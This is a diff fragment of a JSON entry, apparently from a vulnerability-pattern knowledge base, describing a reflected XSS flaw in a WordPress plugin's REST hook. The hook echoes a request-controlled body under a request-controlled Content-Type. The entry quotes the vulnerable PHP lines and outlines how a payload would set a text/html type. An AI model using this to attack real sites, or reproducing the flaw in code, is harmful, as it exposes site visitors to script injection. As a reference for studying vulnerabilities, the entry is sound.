+    "summary": "PHP REST 全局预发送钩子不先限定导出路由，就从当前请求参数读取文件正文与 MIME，并直接设置 Content-Type 后 echo 正文；普通公开 REST 路由也可能被改造成 HTML 文档响应。适用于“文件下载”钩子复用于全站响应的场景；payload 同时控制正文参数与 text/html MIME 参数，避免设置会强制 attachment 的文件名。",
+    "tags": [
+      "PHP",
+      "rest_pre_serve_request",
+      "全局钩子",
+      "可控Content-Type",
+      "可控响应正文",
+      "HTML文档响应"
+    ],
+    "trigger_conditions": [
+      "add_filter( 'rest_pre_serve_request', array( $this, 'serve_file' ), 10, 4 );",
+      "$content = $request->get_param( 'automura_gf_file' );",
+      "$type     = (string) $request->get_param( 'automura_gf_file_type' );",
+      "header( 'Content-Type: ' . $type, true ); // phpcs:ignore WordPress.WP.AlternativeFunctions -- sending the prepared export body.",
+      "echo $content; // phpcs:ignore WordPress.Security.EscapeOutput -- pre-encoded export body."
+    ],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-135428",
+      "https://www.vulncheck.com/advisories/automura-for-gravity-forms-before-1.0.1-reflected-xss-via-automura-gf-file-parameter",
+      "https://plugins.svn.wordpress.org/automura-for-gravity-forms/tags/1.0.0/includes/class-rest-admin.php"
     ]
   }
 ]
